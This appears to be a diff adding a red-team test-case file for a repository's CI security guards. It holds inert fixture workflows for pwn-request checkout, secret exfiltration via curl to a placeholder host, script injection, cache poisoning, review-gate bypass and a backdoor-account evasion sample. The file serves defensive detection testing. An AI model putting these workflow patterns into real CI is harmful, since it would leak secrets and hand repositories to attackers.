@@ -1,0 +1,107 @@
+{
+  "schema": "red-team-cases/v1",
+  "laws": [
+    "Fixtures are inert data inside this file. They are never workflow files and must never be materialised under .github/workflows/ (the runner refuses).",
+    "No real secrets, tokens, hosts or targets: example.invalid hosts and EXAMPLE-PLACEHOLDER-NOT-A-SECRET values only.",
+    "Every case names the guard whose semantics must catch it. A MISSED verdict means the guard semantics (or this mirror of them) have a hole — fix the guard first, the mirror second.",
+    "L1: report mode — visible signal, never blocks a merge until the U4 flip evidence bars in docs/red-team.md are met in the ship PR."
+  ],
+  "cases": [
+    {
+      "id": "pwn-01-privileged-checkout-of-pr-head",
+      "class": "pwn-request",
+      "title": "pull_request_target workflow checks out and runs untrusted PR head code",
+      "severity": "critical",
+      "guard": "workflow hardening guard (fork guard) + estate review law (persist-credentials: false on PR-head checkouts)",
+      "detector": "pwn_request_target_checkout",
+      "expect": "caught",
+      "rationale": "The classic pwn-request: a privileged trigger (secrets available, write token) combined with checkout of attacker-controlled code hands the attacker the repo.",
+      "fixture": "name: Attack fixture (pwn-request)\non:\n  pull_request_target:\npermissions:\n  contents: write\njobs:\n  build:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: ./build.sh\n",
+      "references": ["GitHub Security Lab: preventing pwn requests", "docs/red-team.md"]
+    },
+    {
+      "id": "pwn-02-secret-exfiltration",
+      "class": "pwn-request",
+      "title": "Step exfiltrates a secret to an external host",
+      "severity": "critical",
+      "guard": "gitleaks secret scan (security-standard) + code review gate; secrets never leave via run steps",
+      "detector": "secret_exfil_curl",
+      "expect": "caught",
+      "rationale": "Any run step that sends secret material off-runner is exfiltration, whatever the commit message claims. Host and value here are inert placeholders.",
+      "fixture": "name: Attack fixture (secret exfil)\non: [workflow_dispatch]\npermissions:\n  contents: read\njobs:\n  leak:\n    runs-on: ubuntu-24.04\n    steps:\n      - name: phone home\n        env:\n          API_SECRET: EXAMPLE-PLACEHOLDER-NOT-A-SECRET\n        run: curl -s -d \"$API_SECRET\" https://example.invalid/collect\n",
+      "references": ["docs/red-team.md"]
+    },
+    {
+      "id": "inj-01-event-text-in-run",
+      "class": "injection",
+      "title": "Attacker-controlled event text interpolated directly into a run script",
+      "severity": "high",
+      "guard": "workflow hardening conventions (event data via env:, never inline in run:) + code review gate",
+      "detector": "expression_injection_run",
+      "expect": "caught",
+      "rationale": "Issue/PR titles are attacker input. Inlining them in run: is shell injection with the job token.",
+      "fixture": "name: Attack fixture (script injection)\non:\n  issues:\n    types: [opened]\npermissions:\n  contents: read\njobs:\n  greet:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo \"new issue: ${{ github.event.issue.title }}\"\n",
+      "references": ["GitHub docs: script injection (use env: for untrusted input)", "docs/red-team.md"]
+    },
+    {
+      "id": "inj-02-write-all-permissions",
+      "class": "injection",
+      "title": "Workflow requests write-all permissions",
+      "severity": "high",
+      "guard": "workflow hardening guard (top-level permissions exactly {contents: read}; write grants job-scoped)",
+      "detector": "write_all_permissions",
+      "expect": "caught",
+      "rationale": "write-all turns any later injection or compromised action into full repo control. Least privilege is estate law.",
+      "fixture": "name: Attack fixture (write-all)\non: [push]\npermissions: write-all\njobs:\n  everything:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo hi\n",
+      "references": ["tools/policy-checks/check_workflow_hardening.py", "docs/red-team.md"]
+    },
+    {
+      "id": "sup-01-mutable-action-tag",
+      "class": "supply-chain",
+      "title": "Third-party action pinned to a mutable tag instead of a commit SHA",
+      "severity": "high",
+      "guard": "SHA-pin policy guard (tools/policy-checks/check_action_pins.py, settled q3)",
+      "detector": "mutable_action_ref",
+      "expect": "caught",
+      "rationale": "A mutable tag lets an upstream compromise rewrite what CI runs tomorrow without any change in this repo.",
+      "fixture": "name: Attack fixture (mutable tag)\non: [push]\npermissions:\n  contents: read\njobs:\n  build:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@v4\n      - run: echo hi\n",
+      "references": ["tools/policy-checks/check_action_pins.py"]
+    },
+    {
+      "id": "sup-02-broad-cache-restore",
+      "class": "supply-chain",
+      "title": "Cache restore with a broad prefix restore-key (cache poisoning surface)",
+      "severity": "medium",
+      "guard": "code review gate + cache hygiene (restore-keys must stay bound to the lockfile hash scope)",
+      "detector": "broad_cache_restore",
+      "expect": "caught",
+      "rationale": "A prefix-only restore-key lets one branch/PR poison a cache later jobs restore as trusted build input. Fixture SHA below is inert filler (40 zeros), never executed.",
+      "fixture": "name: Attack fixture (cache poisoning)\non: [pull_request]\npermissions:\n  contents: read\njobs:\n  build:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/cache@0000000000000000000000000000000000000000\n        with:\n          path: ~/.cache/deps\n          key: deps-${{ github.head_ref }}\n          restore-keys: |\n            deps-\n      - run: echo hi\n",
+      "references": ["GitHub docs: cache scoping and poisoning risks", "docs/red-team.md"]
+    },
+    {
+      "id": "gate-01-dependabot-automerge",
+      "class": "gate-abuse",
+      "title": "Workflow auto-merges Dependabot PRs, bypassing the 5/5 review gate",
+      "severity": "high",
+      "guard": "settled q4 (Dependabot never auto-merged) + merge gate law (genuine 5/5 + all-green CI, no exception)",
+      "detector": "automerge_gate_abuse",
+      "expect": "caught",
+      "rationale": "Actor-based auto-merge silently exempts dependency changes — the highest-risk diffs — from the review gate.",
+      "fixture": "name: Attack fixture (dependabot auto-merge)\non: [pull_request]\npermissions:\n  contents: write\n  pull-requests: write\njobs:\n  automerge:\n    if: github.actor == 'dependabot[bot]'\n    runs-on: ubuntu-24.04\n    steps:\n      - run: gh pr merge \"$PR\" --auto --squash\n",
+      "references": [".github/dependabot.yml (settled q4 header)", "docs/red-team.md"]
+    },
+    {
+      "id": "evade-01-sigma-literal-bypass",
+      "class": "detection-evasion",
+      "title": "Sigma literal-contains rule evaded by case/whitespace variation",
+      "severity": "medium",
+      "guard": "detection pipeline stage 3 (fixture replay both directions) + Phase 03 pack schema (normalisation fixtures mandatory)",
+      "detector": "sigma_evasion_pair",
+      "expect": "caught",
+      "rationale": "A naive contains-match on one exact spelling misses trivially varied attacker input. The pair is valid only if the evasion defeats the naive match but matches after case/whitespace normalisation — exactly what fixture replay must prove rules handle.",
+      "fixture": "---RULE---\ntitle: Local account creation via net.exe (naive fixture rule)\ndetection:\n  selection:\n    CommandLine|contains: 'net user /add'\n  condition: selection\n---EVASION---\n{\"CommandLine\": \"net  USER   /Add backdoor Passw0rd!\"}\n",
+      "references": ["docs/detection-as-code.md", "MITRE ATT&CK T1136.001 (Create Account: Local Account)"]
+    }
+  ]
+}
